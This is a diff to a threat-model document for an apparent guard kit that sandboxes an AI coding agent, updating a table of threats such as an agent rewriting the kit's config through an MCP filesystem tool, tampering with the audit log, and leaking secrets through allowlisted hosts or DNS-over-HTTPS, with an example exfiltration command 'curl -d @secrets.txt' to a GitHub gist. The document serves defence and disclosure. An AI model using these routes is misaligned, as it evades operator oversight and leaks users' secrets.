@@ -67,7 +67,7 @@ exploiting prompt injection to bypass it.
 
 | Threat | Defense | Honest assessment |
 |---|---|---|
-| Meta-attack on the kit itself (write to `~/.claude/scripts/hooks/`, policy files, audit log) | file-access (DEFAULT_BLOCKED_ABSOLUTE includes all of them) + sandbox-exec (tmpfs/ro-bind in sandbox) | Covered as of v0.3.0. The kit is bootstrapped by the operator outside an agent session — no agent path can modify it. |
+| Meta-attack on the kit itself (write to `~/.claude/scripts/hooks/`, policy files, `command-allowlist.json`, audit log) | file-access (DEFAULT_BLOCKED_ABSOLUTE includes all of them) + sandbox-exec (tmpfs/ro-bind in sandbox) + mcp-guard (same paths blocked on the MCP surface as of v0.4.0) | Covered as of v0.3.0 for Bash/file surfaces; the MCP surface was closed in v0.4.0 (previously an MCP filesystem tool could rewrite the config). The kit is bootstrapped by the operator outside an agent session — no agent path can modify it. |
 | Tamper with audit log to cover tracks | audit-log (SHA-256 hash chain) + file-access (writes blocked) | Tamper-evident, not tamper-proof. `scripts/verify-audit.js` detects modifications. The file itself can't be written by an agent via tool calls but a sufficiently capable sandbox escape could touch it. |
 | Exfiltration through allowlisted destinations (POST a secret to `api.github.com`) | secret-scan on Write/Edit + mcp-guard content scan | **Partial.** The kit gates *destinations* by hostname; it does not inspect *what is sent* to an allowlisted destination. `curl -d @secrets.txt https://api.github.com/gists` is not blocked. Keep the allowlist tight. |
 | DNS-over-HTTPS exfil through allowlisted DoH provider | network-egress (warns when known DoH host on allowlist) | **Warning, not block.** Operator must decide whether to allow DoH providers; the kit surfaces the channel exists. Set `allowDohProviders: true` in `network-allowlist.json` to suppress. |
@@ -126,6 +126,13 @@ The kit relies on the operator to:
   party that gets compromised, the kit cannot save you.
 - Keep bwrap installed and functional. Without it, you have regex-only
   protection, which is much weaker.
+- Keep `~/.claude/command-allowlist.json` **minimal and specific**. Every entry
+  is a command the agent may run past the guards. Prefer exact `allowedCommands`
+  over `allowedPatterns`; a loose pattern (e.g. bare `curl`) is a blanket hole.
+  Add entries only via `!`-run `allow-command` or by editing the file yourself —
+  never delegate that to the agent (it is write-protected precisely so you
+  can't be tricked into it). For a genuine one-off, `! <command>` is safer than
+  a lasting allowlist entry.
 
 ## Reporting a bypass
 
